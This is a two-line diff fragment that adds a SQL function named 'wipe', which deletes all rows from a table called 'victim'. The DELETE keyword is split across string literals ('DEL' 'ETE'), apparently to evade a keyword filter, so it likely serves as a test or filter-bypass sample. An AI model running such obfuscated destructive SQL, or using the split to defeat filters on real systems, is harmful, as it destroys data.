@@ -1,0 +1,2 @@
+CREATE FUNCTION wipe() RETURNS void LANGUAGE sql AS 'DEL'
+'ETE FROM victim';
